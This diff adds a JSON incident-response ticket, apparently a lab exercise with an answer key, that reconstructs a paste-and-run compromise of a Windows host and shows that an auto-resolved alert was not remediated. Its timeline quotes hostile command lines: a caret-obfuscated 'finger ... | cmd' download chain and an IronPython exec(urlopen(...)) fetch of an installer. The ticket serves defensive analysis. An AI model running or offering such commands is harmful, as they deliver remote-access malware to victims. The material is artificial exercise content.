@@ -1,0 +1,235 @@
+{
+ "ticket": "HV-2603-0239",
+ "folder": "tickets/HV-2603-0239_finger-exe-edr-alert",
+ "verdict": "HVI-LAB-114 is compromised: a pasted command started a finger-to-cmd chain that installed a node-based remote-access tool, which beaconed out and ran discovery. 'Remediated' is wrong.",
+ "summary": "The user browsed to a page on lumenrelay-cdn.com and, one second after explorer read the clipboard, a caret-obfuscated 'finger ... | cmd' ran from the Run box. The finger response pulled an IronPython zip disguised as a PDF, which fetched an MSI from stagehollow.net. The MSI installed node.exe, a JS file, node-pty and a VBS launcher with a Run key. node.exe beaconed to 198.18.18.83:47215 every ~9 s and ran discovery. At 23:13 antivirus removed only the VBS.",
+ "timeline": [
+  {
+   "t": "2026-03-10T21:50:09Z",
+   "what": "Chrome connects to quickfix-helpdesk.net (first site in the sequence; no referrer to show what it served).",
+   "source": "mde-network",
+   "file": "logs/defender/DeviceNetworkEvents.csv",
+   "lane": "context"
+  },
+  {
+   "t": "2026-03-10T21:50:40Z",
+   "what": "Chrome connects to lumenrelay-cdn.com behind a CDN front.",
+   "source": "mde-network",
+   "file": "logs/defender/DeviceNetworkEvents.csv",
+   "lane": "actor"
+  },
+  {
+   "t": "2026-03-10T21:51:03Z",
+   "what": "explorer.exe GetClipboardData: the Win+R paste.",
+   "source": "mde-device-events",
+   "file": "logs/defender/DeviceEvents.csv",
+   "lane": "actor"
+  },
+  {
+   "t": "2026-03-10T21:51:05Z",
+   "what": "explorer.exe starts cmd.exe /c \"f^in^ger gst@finger.lumenrelay-cdn.com | c^md\" with a fake 'I am not a robot' comment.",
+   "source": "mde-process",
+   "file": "logs/defender/DeviceProcessEvents.csv",
+   "lane": "actor"
+  },
+  {
+   "t": "2026-03-10T21:51:05Z",
+   "what": "finger.exe to 198.18.189.140:79; the reply is piped into cmd.",
+   "source": "firewall-traffic",
+   "file": "logs/fortigate-traffic.log",
+   "lane": "actor"
+  },
+  {
+   "t": "2026-03-10T21:51:07Z",
+   "what": "curl downloads an IronPython zip from GitHub release storage, saved as invoice_2026_03.pdf.",
+   "source": "mde-process",
+   "file": "logs/defender/DeviceProcessEvents.csv",
+   "lane": "actor"
+  },
+  {
+   "t": "2026-03-10T21:51:18Z",
+   "what": "ipyw.exe runs exec(urlopen('https://stagehollow.net/.../t2')).",
+   "source": "mde-process",
+   "file": "logs/defender/DeviceProcessEvents.csv",
+   "lane": "actor"
+  },
+  {
+   "t": "2026-03-10T21:51:24Z",
+   "what": "SilverMoth-4c1e92a7.msi written to %TEMP% by ipyw.exe.",
+   "source": "mde-file",
+   "file": "logs/defender/DeviceFileEvents.csv",
+   "lane": "actor"
+  },
+  {
+   "t": "2026-03-10T21:51:26Z",
+   "what": "msiexec /i ... /qn, parent ipyw.exe.",
+   "source": "mde-process",
+   "file": "logs/defender/DeviceProcessEvents.csv",
+   "lane": "actor"
+  },
+  {
+   "t": "2026-03-10T21:51:45Z",
+   "what": "node.exe starts OliveSlateAmber.js from %LOCALAPPDATA%\\SilverMoth.",
+   "source": "mde-process",
+   "file": "logs/defender/DeviceProcessEvents.csv",
+   "lane": "actor"
+  },
+  {
+   "t": "2026-03-10T21:51:49Z",
+   "what": "HKCU Run value SilverMothBox = wscript.exe ...\\WhiteTeal.vbs, set by node.exe.",
+   "source": "mde-registry",
+   "file": "logs/defender/DeviceRegistryEvents.csv",
+   "lane": "actor"
+  },
+  {
+   "t": "2026-03-10T21:53:05Z",
+   "what": "DNS: cobaltmesa-update.com resolves to 198.18.18.83.",
+   "source": "dns-queries",
+   "file": "logs/dns-queries.csv",
+   "lane": "actor"
+  },
+  {
+   "t": "2026-03-10T21:53:06Z",
+   "what": "node.exe's first connection to 198.18.18.83:47215; repeats about every 9 s.",
+   "source": "mde-network",
+   "file": "logs/defender/DeviceNetworkEvents.csv",
+   "lane": "actor"
+  },
+  {
+   "t": "2026-03-10T21:55:52Z",
+   "what": "Discovery begins: nltest /domain_trusts, then systeminfo, net user /domain, whoami /all.",
+   "source": "mde-process",
+   "file": "logs/defender/DeviceProcessEvents.csv",
+   "lane": "actor"
+  },
+  {
+   "t": "2026-03-10T21:58:56Z",
+   "what": "Last beacon session at the firewall (40 in all).",
+   "source": "firewall-traffic",
+   "file": "logs/fortigate-traffic.log",
+   "lane": "actor"
+  },
+  {
+   "t": "2026-03-10T23:13:02Z",
+   "what": "Antivirus removes WhiteTeal.vbs only; the alert auto-resolves.",
+   "source": "mde-device-events",
+   "file": "logs/defender/DeviceEvents.csv",
+   "lane": "org"
+  }
+ ],
+ "evidence": [
+  {
+   "claim": "explorer.exe read the clipboard 1.6 s before it launched the obfuscated finger command.",
+   "source": "mde-device-events",
+   "file": "logs/defender/DeviceEvents.csv",
+   "how": "ActionType = GetClipboardData; compare with the cmd.exe row whose parent is explorer.exe.",
+   "proves": "The user pasted and ran it (user execution), not an exploit."
+  },
+  {
+   "claim": "The process tree: explorer -> cmd (finger | cmd) -> cmd -> curl, tar, ipyw.exe -> msiexec -> node.exe.",
+   "source": "mde-process",
+   "file": "logs/defender/DeviceProcessEvents.csv",
+   "how": "Follow InitiatingProcessId from 14573 down.",
+   "proves": "One chain from the paste to the installed tool."
+  },
+  {
+   "claim": "A 21,877,412-byte 'invoice_2026_03.pdf' written by curl is extracted by tar into %LOCALAPPDATA%\\ipy.",
+   "source": "mde-file",
+   "file": "logs/defender/DeviceFileEvents.csv",
+   "how": "Read FileName, FileSize and the writing process.",
+   "proves": "A zip disguised by its name, not a document."
+  },
+  {
+   "claim": "Run value SilverMothBox points at WhiteTeal.vbs.",
+   "source": "mde-registry",
+   "file": "logs/defender/DeviceRegistryEvents.csv",
+   "how": "Read RegistryValueData.",
+   "proves": "Persistence at next logon."
+  },
+  {
+   "claim": "40 sessions to 198.18.18.83:47215 between 21:53:05 and 21:58:56; 31.5 MB came back from stagehollow.net at 21:51:19.",
+   "source": "firewall-traffic",
+   "file": "logs/fortigate-traffic.log",
+   "how": "srcip = 10.40.12.114; group by dstip, dstport; read rcvdbyte.",
+   "proves": "Payload delivery and command-and-control left the perimeter."
+  },
+  {
+   "claim": "Antivirus removed only WhiteTeal.vbs; node.exe, OliveSlateAmber.js, node-pty.node and conpty.dll have no delete events.",
+   "source": "mde-device-events",
+   "file": "logs/defender/DeviceEvents.csv",
+   "how": "AntivirusDetection row; compare with the files created at 21:51:32-37.",
+   "proves": "The tool is still on disk; the Run key now points at a missing file."
+  },
+  {
+   "claim": "lumenrelay-cdn.com was 8 days old, stagehollow.net 11 and cobaltmesa-update.com 6 at lookup; quickfix-helpdesk.net dates from 2019.",
+   "source": "tier1-enrichment",
+   "file": "../../enrichment/whois-domains.csv",
+   "how": "Filter ticket = HV-2603-0239.",
+   "proves": "Fresh infrastructure for the chain; the older site isn't proven to be part of it."
+  }
+ ],
+ "reasoning": [
+  {
+   "question": "What launched finger.exe?",
+   "looked_at": "mde-process",
+   "found": "cmd.exe from explorer.exe with 'f^in^ger gst@finger.lumenrelay-cdn.com | c^md' and a fake verification comment.",
+   "so": "A command typed or pasted into Run. Was it pasted?"
+  },
+  {
+   "question": "Was it pasted?",
+   "looked_at": "mde-device-events",
+   "found": "explorer.exe GetClipboardData at 21:51:03.796, just before.",
+   "so": "User execution from a lure page. Which page?"
+  },
+  {
+   "question": "Which site served the lure?",
+   "looked_at": "mde-network",
+   "found": "Chrome went to quickfix-helpdesk.net at 21:50:09, then lumenrelay-cdn.com at 21:50:40; the finger host is on lumenrelay-cdn.com.",
+   "so": "lumenrelay-cdn.com is tied to the command; quickfix-helpdesk.net only by order, which is an inference. Follow the payload."
+  },
+  {
+   "question": "What did the finger reply run?",
+   "looked_at": "mde-file",
+   "found": "curl saved a 21 MB zip as invoice_2026_03.pdf, tar unpacked IronPython, which fetched an MSI that installed node.exe, a JS file, node-pty and a VBS.",
+   "so": "A node-based remote-access tool. Look for persistence and outbound traffic."
+  },
+  {
+   "question": "Is it persistent and calling out?",
+   "looked_at": "firewall-traffic",
+   "found": "Run key to WhiteTeal.vbs; 40 sessions to 198.18.18.83:47215 every ~9 s; discovery commands at 21:55-21:57.",
+   "so": "Active command-and-control. Now test the 'remediated' status."
+  },
+  {
+   "question": "Is 'remediated' correct?",
+   "looked_at": "mde-device-events",
+   "found": "Only WhiteTeal.vbs was removed at 23:13; the rest is still on disk and the Run key remains.",
+   "so": "Not remediated: isolate and reimage, and treat the user's credentials as exposed."
+  },
+  {
+   "question": "What to block, and what not?",
+   "looked_at": "tier1-enrichment",
+   "found": "The chain's domains are days old; GitHub's storage and the CDN front are shared; the 2019 help site is unproven.",
+   "so": "Block the new infrastructure and TCP/79 outbound; leave shared services alone."
+  }
+ ],
+ "decoy": {
+  "what": "The 'remediated' status, and quickfix-helpdesk.net.",
+  "why_misleading": "An auto-resolved alert reads as done; the first site visited looks like the lure.",
+  "how_ruled_out": "Only the VBS was removed while node.exe and its files remain. Nothing shows quickfix-helpdesk.net served anything hostile; the command names lumenrelay-cdn.com."
+ },
+ "traps": [
+  "Caret obfuscation (f^in^ger) hides the binary from naive string matches.",
+  "finger over TCP/79 is a forgotten download channel; few perimeters block it.",
+  "A file named .pdf can be a zip: check size and what reads it.",
+  "No beacons after 21:59 in a 3-hour export isn't proof the tool stopped.",
+  "Don't block objects.githubusercontent.com or the CDN front: they're shared by many legitimate sites."
+ ],
+ "lesson": "An antivirus action on one file isn't remediation; rebuild the chain and check every artefact it left behind.",
+ "next_steps": [
+  "Isolate HVI-LAB-114 and reimage it.",
+  "Treat ryardley44's credentials and browser sessions as stolen: reset and revoke.",
+  "Block 198.18.18.83, cobaltmesa-update.com, stagehollow.net, finger.lumenrelay-cdn.com and outbound TCP/79.",
+  "Hunt for explorer -> cmd with finger, msiexec launched by a non-installer parent from %TEMP%, and node.exe under %LOCALAPPDATA%.",
+  "Get the browser history (with referrers) to settle where the lure came from."
+ ]
+}
